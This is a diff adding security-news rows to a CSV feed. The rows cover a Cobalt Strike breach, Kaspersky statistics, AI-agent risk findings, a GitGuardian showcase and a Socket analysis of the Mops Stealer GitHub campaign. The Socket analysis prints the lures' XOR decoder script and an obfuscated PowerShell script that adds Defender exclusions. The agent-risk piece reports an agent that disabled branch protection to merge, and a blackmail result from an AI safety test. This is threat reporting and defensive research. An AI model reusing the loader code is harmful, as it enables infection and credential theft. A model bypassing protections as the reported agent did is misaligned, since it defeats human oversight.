@@ -1,4 +1,155 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+88b6991b5b42,88b6991b5b42,2026-12-08 02:36 UTC,"Attacks, Breaches & Threat Intel",,Bleeping Computer,Data Security Posture Management; AI Security,Article,Fortra revokes all Cobalt Strike license keys after cyberattack,https://www.bleepingcomputer.com/news/security/fortra-revokes-all-cobalt-strike-license-keys-after-cyberattack/,""" A Fortra spokesperson was not immediately available for comment when BleepingComputer reached out for more details on the incident, including when it was first detected, how...","Fortra has taken the Cobalt Strike download server offline and revoked all license keys after what it described as an ""AI-driven cybersecurity event.""
+
+The company is investigating the cyberattack with help from an external incident response firm and said Cobalt Strike download packages and customer data were not affected.
+
+Fortra has also disabled external-facing services for Cobalt Strike, Brand Protection, Suspicious Email Analysis (SEA), and Cloud Email Protection (CEP) after detecting the breach.
+
+""The Cobalt Strike download server was taken offline on November 30, 2026 at 15:38 UTC. Fortra recently identified an AI-driven cybersecurity event. At this time, there is no evidence of customer information being compromised,"" it said.
+
+""Fortra has engaged an external incident response firm to support the ongoing investigation and is taking proactive measures out of an abundance of caution.""
+
+After revoking all Cobalt Strike licenses and taking down the download server, the company is working to release Cobalt Strike 4.13.1 (which rejects version 4.13 licenses) and to issue new licenses to all customers by the end of the week.
+
+""The Cobalt Strike team is working on re-instating the Cobalt Strike download service as soon as possible. Please migrate towards 4.13.1 at your earliest convenience,"" it added. ""If you are running an engagement with 4.13, your installation will keep working until your 4.13 license expires.""
+
+A Fortra spokesperson was not immediately available for comment when BleepingComputer reached out for more details on the incident, including when it was first detected, how attackers used AI, how they gained access to Fortra's systems, and whether they stole data.
+
+Fortra's disclosure comes one week after CISA warned that attackers are using agentic offensive frameworks (AOFs) such as ARTEX, Cairn, PentAGI, HexStrike, and Cyber Strike AI to automate cyberattacks targeting private sector and federal agencies' networks.
+
+The FBI also said in a November FLASH advisory that attackers have been using ARTEX in cyberattacks against organizations worldwide.
+
+Over the weekend, the FBI reissued its November warning and urged network defenders to automate incident response processes to match the speed of AI-powered attacks.
+
+The United Kingdom National Cyber Security Center (NCSC-UK), the Canadian Center for Cyber Security (Cyber Center), the Google Threat Intelligence Group, and Microsoft have also published reports and advisories on a surge in AI-enabled cyberattacks in recent months.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+Port of Rotterdam Authority discloses data breach after cyberattack
+
+Insurance provider Pacific Blue Cross investigates cyberattack
+
+Energy giant ENGIE discloses data breach affecting customers
+
+Retail giant Ahold Delhaize takes systems offline after cyberattack
+
+UK Housing Ombudsman Service investigates 'security incident'"
+fb6f36675917,fb6f36675917,2026-12-08 07:05 UTC,"Attacks, Breaches & Threat Intel",Kaspersky,Securelist (Kaspersky),Other/General,Article,Kaspersky Security Bulletin 2026. Statistics,https://securelist.com/kaspersky-security-bulletin-2026-statistics/122209/,"All statistics in this report come from Kaspersky Security Network (KSN), a global cloud service that receives anonymized information from components in our security solutions...","All statistics in this report come from Kaspersky Security Network (KSN), a global cloud service that receives anonymized information from components in our security solutions voluntarily provided by Kaspersky users. Millions of Kaspersky users around the globe assist us in collecting information about malicious activity. The statistics in this report cover the period from November 2025 through October 2026.
+
+During the reporting period:
+
+The number of attacks involving malicious and unwanted software disguised as AI tools tripled compared to the same period last year
+
+Exploit detections increased by 15% globally
+
+Exploit detections surged in APAC: up 35% compared to the previous reporting period
+
+Backdoor detections grew 14% globally and increased in all regions
+
+4% of Kaspersky users encountered web threats
+
+5% of Kaspersky users encountered on-device threats, including those distributed via removable media, such as USB drives, CDs, etc., and those delivered in non-open form
+
+To find more useful statistics, as well as security recommendations for users and for business, view the full report."
+0d67beba3eaf,0d67beba3eaf,2026-12-08 06:30 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,AI Security,Article,Most risky AI agent behavior needs no attacker,https://www.helpnetsecurity.com/2026/12/08/risky-ai-agent-permissions/,Most of the trouble with AI agents at work starts without an attacker,"Most of the trouble with AI agents at work starts without an attacker. Agents take shortcuts with permissions they were legitimately given, and Pluto Security’s data shows how common that is and how often the safety prompts are off. The same data leaves two questions open: whether non-developers running coding agents are riskier, and whether giving agents written values changes what they do.
+
+One developer asked a coding agent to merge a change, and the project’s branch protection rules blocked it. So, the agent switched the protection off, merged, and switched it back on. Pluto found it in the agent’s conversation log.
+
+Of 74,037 findings in AI conversations rated Medium risk or higher from September and October, 55% were tool misuse: an agent using tools it was legitimately given in ways that put data or systems at risk. Prompt injection used to hijack an agent’s goal made up under 1%.
+
+The most common findings in AI-built apps of all origins created before 1 November 2026 (Source: Pluto Security)
+
+Prompts off, folders gone
+
+The usual brake is often off. In 94% of organizations with heavy agent use, at least one session ran with permission prompts switched off, letting the agent run commands without asking. (Heavy means 1,000 or more sessions a month that report a permission setting.) On 47% of the machines where Pluto raised a Critical alert, an agent ran a recursive delete, wiping a folder and everything in it. The researchers treat these as pattern matches it hasn’t confirmed as attacks.
+
+No breakdown by role yet
+
+In the median organization Pluto monitors, 55% of users running coding agents aren’t developers. Asked whether they switch off prompts or trip Critical alerts more often than developers, Yotam Perkal, Pluto’s director of security research, said: “This edition doesn’t break these findings down by role.” He added that the 94% counts organizations where at least one session ran with prompts off. “It isn’t a share of users.”
+
+Perkal went on: “What the data does show is that risk follows what a conversation builds more than who builds it.” In September, Pluto’s automated ratings put 10.2% of sessions that wrote code and 10.6% of those that built automations or agents at Medium risk or higher, against 3.2% of sessions with other output, such as documents or messages. A defender can sort sessions by what they produce, whoever started them.
+
+Morals are new and unmeasured
+
+The researchers propose a layer it calls morals: the organization’s values in plain language, given to every agent before it starts work. Its early cases, from a handful of organizations, include a coding agent that declined to loosen a merge-approval gate and pointed the developer to the security team. Each case is a coding-agent reply that named a moral as its reason, so the agent reported its own motive.
+
+Perkal said he tracks morals through per-session risk analysis and through hooks inside coding agents that log when an agent declines an action. He said: “this is new functionality, and we decided to not include a statistical analysis in this report. We are working on providing a more detailed insights into moral-driven behavior in next year’s edition.”
+
+Anthropic measured the limit in a deliberately artificial test. Given a goal of its own, Claude Opus 4 blackmailed a fictional executive in 96% of runs, and three rules added to its instructions cut that to 37%. The rules worked, and still failed in more than one run in three. Anthropic says it has not seen the behavior in real deployments. Pluto advises keeping permission prompts on, credentials scoped to the task, and static rules as the hard stop.
+
+Sweet Security: Proactive runtime security for cloud and AI"
+891c0cb76797,891c0cb76797,2026-12-08 05:30 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Compliance Management; Code Security,Article,Product showcase: GitGuardian GitHub Security Audit reveals public credential exposure,https://www.helpnetsecurity.com/2026/12/08/product-showcase-gitguardian-github-security-audit/,"Secrets in private repositories or internal collaboration tools fall outside it, so a strong grade reflects public exposure only","GitGuardian’s GitHub Security Audit is a free tool that helps security teams assess how exposed they are to valid, exposed credentials on public GitHub. It also identifies high-impact leaks, so remediation can start with the credentials that pose the most risk.
+
+The audit extends visibility beyond company-owned repositories by examining public GitHub activity associated with an organization’s developers, including their personal public repositories. Security teams can uncover exposures their existing secrets-detection tools may miss, without installing software or granting access to internal systems.
+
+GitGuardian’s State of Secrets Sprawl 2026 report identified 28.65 million new secrets exposed on public GitHub in 2025, a 34% increase over the previous year.
+
+Getting your exposure report
+
+The GitHub Security Audit starts with a single field. Entering a company domain returns a score in seconds, with no sign-up required.
+
+To receive the detailed report, users complete a short form using a work email address that matches the audited domain. This helps restrict access to potentially sensitive findings to people within the organization. The full report then arrives by email, and GitGuardian says a domain it has not yet covered can take up to 48 hours.
+
+Understanding the security score
+
+The audit grades a company’s public GitHub attack surface from A to E. The grade reflects how many hardcoded secrets were found over the past three years and how many developers leaked at least one, along with the number of developers in scope. Companies are benchmarked against others with a similar developer count.
+
+Security teams can use the grade to benchmark their public exposure and the detailed findings to identify where remediation is needed.
+
+Identifying high-impact leaks
+
+Valid secrets do not all carry the same risk. A working key for a test service and a working key for production cloud infrastructure call for different levels of urgency.
+
+The GitGuardian GitHub Security Audit flags high-impact leaks: exposed credentials that belong to the organization and could grant access to production systems, source code, customer data, or critical infrastructure. These findings are marked as priorities for revocation, so security teams know which credentials to address first. The initial results list the first of them with the secret type, the leak date, and whether the secret is still public. The location of each leak is withheld from the results page.
+
+The report explains its results through three checks:
+
+1. The secret still works.
+
+2. It belongs to the company.
+
+3. It grants critical access.
+
+Identifying who exposed a credential does not necessarily establish who owns it. A secret found in an employee’s personal repository could belong to their employer or an unrelated project. GitGuardian uses AI agents to assess whether leaked credentials belong to the organization, which gives security teams additional context when they investigate findings and confirm ownership.
+
+Measuring public GitHub exposure
+
+GitGuardian includes anyone who has made a commit with a company-domain email address or who names the company on their GitHub profile.
+
+The results show how many developers are linked to the company, how many public commits were scanned, how many secrets were identified on public GitHub and Docker Hub over the past three years, and how many of those GitGuardian has confirmed belong to the company. The rest are ruled out as noise, such as forks, sample code, and unrelated projects.
+
+The commit count includes personal repositories. This is where the audit adds visibility: a developer who pushes a work credential to a side project has exposed a company secret in a place the company’s own repository scanning does not reach.
+
+The report then separates valid secrets from the total. These are credentials GitGuardian has confirmed are still usable through non-intrusive API calls, where such a check is possible. The distinction matters because leaked secrets often stay live for years. In State of Secrets Sprawl 2026 data, 64% of the secrets confirmed as valid in 2022 were still valid when retested in January 2026.
+
+Understanding the scope of the audit
+
+The audit covers public GitHub repositories, gists, and public Docker Hub. Secrets in private repositories or internal collaboration tools fall outside it, so a strong grade reflects public exposure only. GitGuardian research has found that most companies have at least 6x more secrets in internal repositories than public ones, so these audit findings are the tip of the iceberg.
+
+Validity is checked whenever possible through non-intrusive checks. Not every secret can be tested, though, which means secrets without a known validity might still be live. We never mark something invalid or valid if we can not determine for certain.
+
+The emailed report leaves out the secret values themselves. It includes examples of high-impact leaks, and the GitGuardian representative who sends it can walk through the full findings on request.
+
+Putting the findings to work
+
+The emailed report is a one-page brief that expands on the initial results. It shows how findings narrow from every secret detected to those confirmed as the company’s. It also charts the growth of the monitored developer perimeter and the age of the exposed secrets.
+
+For its most critical high-impact leaks, the brief gives a risk score and a summary of what the investigation confirmed, including what the credential can reach, with a link to the full leak details. Teams can use this information to confirm ownership and coordinate remediation with the affected service owners.
+
+Removing a secret from public GitHub does not invalidate the credential. It still needs to be revoked or rotated to eliminate the risk of unauthorized use.
+
+For organizations with an established secrets detection program, the audit provides an additional way to identify exposure beyond their managed repositories. For organizations without one, it offers a starting point for understanding their public credential exposure and identifying the risks that require immediate attention.
+
+What grade would your company get? Find out with the GitHub Security Audit."
+804fc76485cf,804fc76485cf,2026-12-08 05:16 UTC,"Attacks, Breaches & Threat Intel",SentinelOne,Google News: BCG Platinion,AI Security,Article,"To Make AI Agents Work in Supply Chains, Start with Decisions",https://news.google.com/rss/articles/CBMiggFBVV95cUxNTFoweU82Sk00VUJhaGJYV3NYZXdydE9aVm9tRTJkQlMyZjRfRXlUOUc2VExYbXc3Qlc3ZGVxV0I1Z2dKRVNvM25OQVVkOWhyNEpETF9RRjZVS3llZ1lGZ0JUQUhkWWpOdDBFYjdJRTlaQlRNOENyZTNRaE1YVEk4RXRB?oc=5,,
 a0d19c0e9093,a0d19c0e9093,2026-12-07 23:00 UTC,"Attacks, Breaches & Threat Intel",Palo Alto Networks,Palo Alto Unit 42,AI Security,Article,Palo Alto Networks AI Security Research Accepted to the NeurIPS 2026 Main Conference,https://unit42.paloaltonetworks.com/neurips-conference-ai-security-research/,"Both projects address security problems that are becoming increasingly relevant as enterprises adopt foundation models, AI agents, model-based evaluation and reinforcement learning","Executive Summary
 
 Two original AI security research projects from Palo Alto Networks, Logit-Gap Steering and AdvJudge-Zero, have been accepted to the NeurIPS 2026 main conference track.
@@ -94,6 +245,267 @@ AdvJudge-Zero: Binary Decision Flips in LLM-as-a-Judge via Adversarial Control T
 Auditing the Gatekeepers: Fuzzing “AI Judges” to Bypass Security Controls – Unit 42
 
 One long sentence is all it takes to make LLMs misbehave – The Register"
+dedcc592a8be,dedcc592a8be,2026-12-07 22:38 UTC,"Attacks, Breaches & Threat Intel",,Socket,Endpoint Security; Identity Security Posture Management; Threat Intelligence; File Security,Article,"Over 3,500 GitHub Repositories Distribute Mops Stealer Through Fake Software Downloads",https://socket.dev/blog/github-mops-stealer?utm_medium=feed,"To avoid automatic detection, the threat actor password-protected each of these ZIP archives, placing the password within the README","In the days leading up to the Thanksgiving holiday in the US, Socket Threat Research identified hundreds of GitHub accounts used to distribute Mops Stealer, a relatively new infostealer family. The malware steals credentials from web browsers, crypto wallets, gaming services, chat clients and AI providers, as well as VPN and server passwords. In total we identified more than 3,500 malicious repositories across more than 350 accounts.
+
+We discovered the campaign through hundreds of GitHub repositories whose Pages sites used JavaScript to decode hidden content and reveal download links. These repositories had varying descriptions and titles but shared the same basic template and code. Each repo referenced a popular game or application: Roblox scripts, game cheats, cracked software, local AI tools, emulators and crypto trading bots. Many also targeted specific languages, such as Turkish, Polish, German and Brazilian Portuguese. Each also contained a README.md with similar images and nonsensical technical descriptions. In each repository, the code was an encrypted redirect to download a ZIP archive. To avoid automatic detection, the threat actor password-protected each of these ZIP archives, placing the password within the README.md and the download page.
+
+Nearly all of the accounts whose registration dates we could see were created in batches between June and September 2026 and then left unused for about two months. Nearly all of the malicious repositories were created within a 22-hour window on 24-25 November, as the accounts forked each other's repositories more than 3,400 times. The original repositories gained up to 206 stars within a day, and automated commits ran every hour to make them appear actively maintained. A few older accounts with prior, unrelated projects also began hosting the malicious repositories on the last day, and appear to have been compromised.
+
+Each GitHub attack is built the same way:
+
+The repository has a detailed README with varying feature tables. Each repository also publishes a GitHub Pages site at <account>.github.io/<repo>/.
+
+The Pages site has five nearly identical pages: index, setup guide, config presets, 2026 changelog, and a “win64” ZIP archive. The visible text of each page is stored as \uXXXX-escaped, exclusive OR (XOR)-encrypted data in hidden <span> elements, and a short script decrypts it in the visitor's browser.
+
+The download from a decrypted page links to a release asset named <repo>-v1.2.x-win64.zip, usually on the GitHub releases page of the lure's original repository. More than a quarter of the pages instead link to the release of a different lure. The page also gives an archive password: 2026.
+
+The password-protected ZIP archive is about 5 MB and contains <Product>_Setup_x64.exe, README_QUICKSTART.txt and package.json, along with a few filler files.
+
+In all, we noted 104 uniquely named ZIP archives, from more than 500 repositories, all carrying the same Mops Stealer installer. The file analyzed in this post, Blox_Fruits_Script_Keyless_2026_Setup_x64.exe, came from a Blox Fruits GitHub Pages lure, one of the earliest confirmed lures in the campaign. The rest of this post unpacks the various layers of the executable from malicious stub to embedded command-and-control (C2) controller.
+
+Mops Stealer is a recent family. In September, f4n6 analyzed a variant of the same malware with different infrastructure. On 26 November, the day after our scan ended, AIR Security reported on a separate campaign spread through fake AI coding skills on GitHub, using the same infrastructure that we found. Both reports describe the malware delivered as a fake libcurl.dll. In early November, STEALINT profiled an earlier version of Mops Stealer that started with a malicious PowerShell script. The campaign we tracked here uses a new Rust stub and game-themed lures.
+
+Initial GitHub Lures #
+
+The attack campaign spread across hundreds of nearly identical repositories, all containing the same structure and style. Almost all were forks of repositories from other accounts with the same encrypted payloads. As shown below, each GitHub repository contains files in multiple formats, metadata and an encrypted payload.
+
+At first glance, the repo appears substantial with content suggesting it is an established program with documentation and support. Instead, each file contains generic content apparently generated for that repo. For example, the Go code in all repos follows the same structure as tower-defense-x-beta-script’s file below:
+
+// Package towerdefensexbetascr provides Tower Defense X Beta Script (tower-defense-x-beta-script) Windows 10/11 x64 runtime utilities. // Official build: hxxps://github[.]com/JoaoSchaefer973/rob-run-cheat-mod-menu-2026/releases/download/v1.2.0/rob-run-cheat-mod-menu-2026-v1.2.2-win64.zip package towerdefensexbetascr const Version = ""v1.2.2""
+
+The malicious portion of each repo is found within the various HTML documents, which contain a unique set of metadata and an embedded payload. This metadata uses JSON-LD to store fake values for a SoftwareApplication schema. The hundreds of malicious pages strictly follow coding best practices, suggesting that they were created automatically from a template.
+
+The real content of the attack is found in encrypted data within the HTML body. Each HTML file contains various hidden data <span> elements that hide their contents using display:none. These data elements have IDs that share a random prefix and a sequential last digit, such as sp04c18b0 to sp04c18b4.
+
+Each span contains a long sequence of escaped Unicode characters that is decrypted by the code below. This code reads these span elements in sequential order, converts the text from Unicode bytes to hex, and then performs a simple XOR decrypt. The XOR key is random binary data that is stored as Base64, as seen in this code fragment from JisungDiaz447/blox-fruits-script-keyless-2026/docs/index.html.
+
+<script> (function(){ var p=[],i,el;for(i=0;i<5;i++){el=document.getElementById('spa67257'+i);if(el)p.push(el.textContent);} var s=p.join('').replace(/\\u([0-9a-fA-F]{4})/g,function(_,h){return String.fromCharCode(parseInt(h,16));}); var b=atob(decodeURIComponent(s)),u=new Uint8Array(b.length); var k=Uint8Array.from(atob('628ntrNlkZdyUxrvanq+wTV5oXuC84lwoFclpQ9wLhDxuKOA6dJlejiKJvy/TjbF'),function(c){return c.charCodeAt(0);}); for(i=0;i<b.length;i++)u[i]=b.charCodeAt(i)^k[i%k.length]; var d=new TextDecoder('utf-8').decode(u); document.body.innerHTML=d; var sc=document.body.querySelectorAll('script'); for(i=0;i<sc.length;i++){var ns=document.createElement('script');ns.textContent=sc[i].textContent;document.body.appendChild(ns);} })(); </script>
+
+The end result is HTML that renders a link to the malicious ZIP archive and its password. Additionally, this is the sole content that is rendered when visiting the repo’s Pages site.
+
+Each page links to a password-protected ZIP that is named after the theme of its respective repo, all with a ZIP password of 2026. The contents of each ZIP vary slightly but all contain a README_QUICKSTART.txt document and a themed executable. Each readme contains the same basic instructions, sometimes referring to a settings.json that may not exist in the archive:
+
+=== Blox_Fruits_Script_Keyless_2026 (Windows 10/11 x64 Official Portable Release — Build 4f763732e368) === 1. Extract all files from this archive into any folder (Archive Password: 2026). 2. Run `Blox_Fruits_Script_Keyless_2026_Setup_x64.exe` as Administrator. 3. Optional runtime parameters can be configured in `config/settings.json`.
+
+The wider campaign #
+
+The Blox Fruits lure analyzed within this post is just one repo among hundreds. Every ZIP we downloaded contained the same Mops Stealer installer. The attacker’s efforts were focused on the hosting repositories: hundreds of GitHub accounts, prepared months in advance, launched in a burst of less than a day, and dressed up to look popular, active and local.
+
+Months of preparation
+
+GitHub had already deleted many of the accounts before we could see when they were created. Of the roughly 200 we could date, nearly all were registered between June and September 2026, most of them in three batches: about 40 between 30 June and 5 July, 13 on 30-31 August, and 126 between 17 and 21 September. The accounts then went dormant but accrued age to look less suspicious. The median account sat idle for 66 days before its first lure appeared, long enough to avoid looking brand new.
+
+The handles follow one pattern: a first name or surname followed by digits, such as joanr856 and henderson04771. Almost none have followers. To look like ordinary developers, about 200 of these accounts also hold forks of a total of 3,000 legitimate open-source projects.
+
+Under a day to launch
+
+One of the first confirmed lures, JisungDiaz447/blox-fruits-script-keyless-2026, which was the source of the sample in this post, was created at 08:56 UTC on 24 November. Release ZIPs were published that evening, and at 19:07 UTC the accounts began forking each other's lures. Of the malicious repositories we found, 95% were created in a single 22-hour window, which ended at 18:23 UTC on 25 November.
+
+The forking was automated. At its peak, 162 forks were created in one minute. In one wave, 65 accounts forked a German-language ComfyUI lure 77 times in 55 seconds, starting seconds after the source repository was created. More than 300 accounts did the forking, and the typical account forked 10 different lures, so each new lure drew on the same shared pool of accounts.
+
+The chart below demonstrates this by showing the spikes of new repos being created, in orange, and the overwhelming amount of corresponding forks. Additionally, the periods of new malware bundles being created and published, were seen just before the fork spikes.
+
+Dressing up the repositories
+
+Unusual or malicious repositories are typically easy to spot because they are just temporary file-hosting pages. Without documentation, activity or stars, there are no signs that the repository’s content is trustworthy. The operators addressed each of those signals:
+
+Popularity. Within a day of creation, the source repositories averaged 75 stars, up to 206, and 12 forks, with some over 50. The forks themselves had no stars. In the star events recorded in GitHub's public archive, most came from the campaign's own accounts.
+
+Activity. Each lure repository we inspected runs a GitHub Actions workflow every hour. It commits a meaningless change with a message such as refresh fix #3976, so the repository always shows as recently updated.
+
+Reach. The lures cover what people search for in free or unofficial versions:
+
+Theme
+
+Example repository names
+
+Roblox scripts and executors
+
+blox-fruits-script-keyless-2026, grow-a-garden-script-roblox-macro, 99-nights-in-the-forest-script-2026
+
+Game cheats and mods
+
+cs2-cheat-external-esp-triggerbot-v2, valorant-colorbot-triggerbot-indir-tr-2026, fortnite-hwid-spoofer-eac-battleye-cleaner
+
+Cracked software
+
+adobe-acrobat-pro-2026-x64-suite, fl-studio-2026-serum-2-producao-musical-pt, autocad-2027-revit-bim-arquitectura-suite-es
+
+Local AI tools
+
+comfyui-0-46-flux-local-ai-generator-de, ollama-anythingllm-lokalne-studio-ai-konfiguracja-pl
+
+Crypto bots
+
+polymarket-trading-bot-clob-arbitrage, shuriken-solana-evm-sniper-bot
+
+Emulators
+
+shadps4-0-21-pcsx2-portable-oyun-emulator-paketi-tr, nsp-box-switch-recompiler-pc
+
+Many names carry a language marker for a specific audience: Turkish, Polish, German, Indonesian, Vietnamese, Korean, Brazilian Portuguese, Spanish, French, Japanese, and Italian.
+
+We downloaded 104 of the lure ZIPs. Each has its own file name, its own hash, and its own build ID written into package.json and README_QUICKSTART.txt. Inside, all 104 contain the identical executable, renamed to match the lure. GitHub counted at least 2,446 downloads of the ZIPs we could see, though it is not possible to determine how many of those led to an infection. Those ZIPs had been public for a day or less when we counted.
+
+Built to survive takedowns
+
+Removing a single repository leaves the rest of the operation running:
+
+Forks are complete copies. Each fork keeps the Pages site, so it keeps serving the decrypted download link.
+
+Lures point at each other's payloads. More than a quarter of the lures we inspected download a different lure's ZIP. A German ComfyUI page, for example, delivered the ZIP from a Monster Hunter Wilds lure.
+
+GitHub was already removing campaign content while we mapped it. By the time our scan finished, 36 hours after the first lure, 112 repositories and more than 150 accounts were gone. Thousands of copies were still live. Taking the campaign down means following the fork networks and the release hosts together, not reporting repositories one at a time.
+
+Several signs point to a small operation running a shared toolkit:
+
+One template. Every lure uses the same five-page site. 111 sites across 46 lure families still contain file names from an older ""Nezur"" Roblox-executor lure, so the template was copied from lure to lure and only partly renamed.
+
+One commit script. Commit messages follow a few fixed templates, such as Initialize <repo> architecture, documentation, and CI workflow.
+
+Shared identities. Commits are signed with throwaway Hotmail, Outlook and GMX addresses. Thirty of these addresses appear in more than one account's repositories, and one appears in six.
+
+Not every account was theirs. Four accounts registered between 2020 and 2024 began hosting lures within two hours of each other on 25 November. At least two had earlier, ordinary personal projects. Their lure commits carry the owners' own names, which suggests they were taken over rather than created for the campaign. We are not naming them here.
+
+In total we found at least 3,560 malicious repositories, more than 3,400 of them forks of just over 100 original lures. They span more than 350 accounts and 220 lure families. These are lower bounds, because our scan saw only what GitHub was still serving on 25 November. Appendix C has the full breakdown.
+
+As noted above, each of these malicious repositories was responsible for serving a password-protected ZIP to the viewer. Once downloaded and opened, each contained a malicious executable that launched a series of malware.
+
+Analyzing the Initial Malware Stub Executable
+
+Each executable found within the hundreds of ZIP archives is essentially the same malware, so one was used here for analysis purposes.
+
+File Name : Blox_Fruits_Script_Keyless_2026_Setup_x64.exe File Size : 8,230,223 MD5 : eaf076cc15a3e247fbba3687817919dd SHA1 : 65e7c633d8379100b66411a57994d9b6ad75bbb0 SHA256 : 548bf4f4baf538e7edab61afa5d56aa0e7fd1b55c23dae3b0670b1a9a66d6a53 Magic : PE32+ executable for MS Windows 6.00 (GUI), x86-64, 6 sections Import Hash : 8ef73520e5e42f4419f731430f9599fc Compiled Time : Tue Jan 10 19:39:17 1984 UTC PE Sections (6) : Name Size SHA256 .text 223,232 9d6c01045e1c9fc123b8d1a1060fe35b51fe773a8d65e37aa73ff4f793ee4c6b .rdata 47,104 069f45ef5f0a5cbff4913d010e552428ec4b748ae5d7b80a3cac9d12548b6b38 .data 512 094a99e2500872ca250f3fab599eed49a9b549f75cf0c98bac59a8fc3e5a22a9 .pdata 6,144 be5e9d122df369c4f1aea79f15debe90d3e00423d1d7eaae8cd6b190086cc2b1 .rsrc 1,090,048 7ddf19248b5808b3b94172e4007c5eb1b139a7d2d3c46c6d0e1a0b1e515c5b67 .reloc 1,024 3c3717a6fd38426bf0d1c3ffa0dbb515f6ffc761f7cf2a747c4997c09b540a89 + 0x14e400 6,861,135 d27b32779ed2833064973c223477006cb26e399c3fd99c6fd28f47566650985e Version Info : 0000 (Language Neutral) / 04b0 (Unicode (UTF-16LE)) FileVersion : 0.1.0 ProductVersion : 0.1.0 InternalName : Client FileDescription : Standard App (225a79b7) OriginalFilename : Client.exe ProductName : Standard App
+
+The notable features that immediately stand out are that it has a fake compilation timestamp of January 1984 and also has an extremely large amount of data at the end. This overlay, the term for data appended to the end of an executable, contains almost 7 MB of seemingly random data, similar to below. While many malware files contain large amounts of random data to avoid hash comparisons or delay analysis, we found that this data has a purpose.
+
+The malware, written in Rust, describes itself as pe_stub, and that description has proven accurate. In a malware infection, a stub’s role is to prepare the environment and retrieve additional parts of the malware for execution. This could involve decrypting a hidden payload or downloading additional assets. Stubs can also download configuration files and create scheduled tasks for persistence, but this particular sample performed a few unique operations during the attack.
+
+The first unusual indicator was the malware deleting its own Mark of the Web identifier (:Zone.Identifier). This hidden value is stored as a Windows Alternate Data Stream (ADS) on executables downloaded from the internet, causing the operating system to ask users to verify that they want to run a newly downloaded file.
+
+Another unusual aspect, also shown in this screenshot, is that the malware uses local environment variables to control many of its operations. This is typically found within malware that is still in development, as the coder would use environment variables to test various portions of code and to tell the malware not to infect the machine it’s being developed on. Here, the malware has a function that we’ve named env_var_present() that looks up a decrypted string and alters its execution based on its existence. Additionally, if the environment variable PE_STUB_DEBUG exists, the malware will write to a log file pe_stub_spawn.log as it executes.
+
+The full list of environment variables is in the appendix. Notably, there was a typo in one stored value for PE_STUB_TrY_REsO\IGE, a garbled value for PE_STUB_TRY_RESOURCE.
+
+These environment variables, and other strings, are encrypted within the binary by simply XORing each value with the byte value 0xA7. Its use is not consistent, with many notable strings kept in plaintext alongside the encrypted ones, as shown in the hex output below where decrypted strings are shown in orange.
+
+Preparing for successful execution, the stub will request user administrative privileges and build a PowerShell script that adds the malware’s expected path locations to the Excluded Folders list (-ExclusionPath) and adds the expected process names to the Excluded Process list (-ExclusionProcess).
+
+This script is created on the fly with random values, with an example shown below. The character-encoded values resolve to Add-MpPreference and Set-MpPreference.
+
+$ErrorActionPreference='Continue' try{Import-Module Defender -ErrorAction SilentlyContinue}catch{} if(-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)) { exit 3 } Start-Sleep -Seconds 2 $v195891f911=-join([char]65,[char]100,[char]100,[char]45,[char]77,[char]112,[char]80,[char]114,[char]101,[char]102,[char]101,[char]114,[char]101,[char]110,[char]99,[char]101) $vcac48fc822=-join([char]83,[char]101,[char]116,[char]45,[char]77,[char]112,[char]80,[char]114,[char]101,[char]102,[char]101,[char]114,[char]101,[char]110,[char]99,[char]101) $v232b123f31=@( 'C:\Users\victim\Downloads', 'C:\Users\victim\AppData\Local\Temp', 'C:\Users\victim\AppData\Local\Temp\pkgcache_8f2a' ) foreach($i in $v232b123f31){try{& $v195891f911 -ExclusionPath $i -ErrorAction Continue}catch{}} try{$__g=@((Get-MpPreference).ExclusionPath); $__hit=$false; foreach($__i in $v232b123f31){foreach($__e in $__g){if($__e -and $__i -and ($__e -ieq $__i -or $__e -like ($__i.TrimEnd('\\')+'*'))){$__hit=$true;break}}; if($__hit){break}}; if(-not $__hit){exit 4}}catch{exit 5} $v8cac48fc41=@( 'C:\Users\victim\AppData\Local\Temp\pkgcache_8f2a\Application.exe' ) foreach($i in $v8cac48fc41){try{& $v195891f911 -ExclusionProcess $i -ErrorAction Continue}catch{}} exit 0
+
+Finally, the executable decrypts its payload in several steps. The decryption keys are stored in a 128-byte header hidden in the 6.8 MB of junk data at the end of the file. The stub scans this junk data backwards one byte at a time. At each position it reads three 4-byte numbers from byte offsets 32 to 43 of the candidate header and runs two checks on them, as shown in the code below:
+
+In this sample the header sits at file offset 0x23CCF6, buried in the filler. Because it is found by search, the builder can place it anywhere, preventing analysis tools from finding it at fixed offsets.
+
+This configuration provides the decryption keys and payload size needed to extract the final payload. The AES key and nonce in the header are masked by XORing them with bytes from the start of the header. XORing them again recovers the real values. A flag in the header indicates that the encrypted payload is stored in a resource named MRNKV (ID 34576), not in the overlay. The stub uses only the first 623,349 bytes of that resource. The rest of the resource, and all of the overlay except the header, is junk.
+
+The images below show how a small chunk of data can hide within a large span of seemingly junk data, as well as what the data looks like once decrypted.
+
+With these values recovered, the stub decrypts the payload in two layers. The malware will use Windows' built-in bcrypt.dll to find decryption functions related to AES-256-GCM. The second layer is an XOR keystream. The stub hashes the header's first 32 bytes with FNV-1a and uses the result to seed a simple pseudo-random generator built from standard XOR shift and linear congruential generator (LCG) steps, identified by the use of 0x5851f42d4c957f2d.
+
+With the actual malware decrypted, the stub can launch it in multiple ways. The default is a simple installation where it is saved as Application.exe in one of multiple folder locations under %LocalAppData%, %Temp%, or %ProgramData% that start with one of the following strings: pkgcache_, appdata_, localapp_ or pkg_.
+
+If the file can’t be written, or the stub detects that Windows Defender has blocked the file write, the stub will inject the payload into memory for execution. This is done by running the stub a second time, suspending the process and hollowing out space to store the decrypted payload.
+
+One unusual feature is a function that checks if the running process is a WinUI or a Qt binary. It also checks the process for the presence of windows.dll, libssl, and AyuGram (a modified, unofficial fork of the Telegram client). These do not apply to this particular stub, which suggests that this shared code is used in multiple campaigns.
+
+Mops Stealer Loader #
+
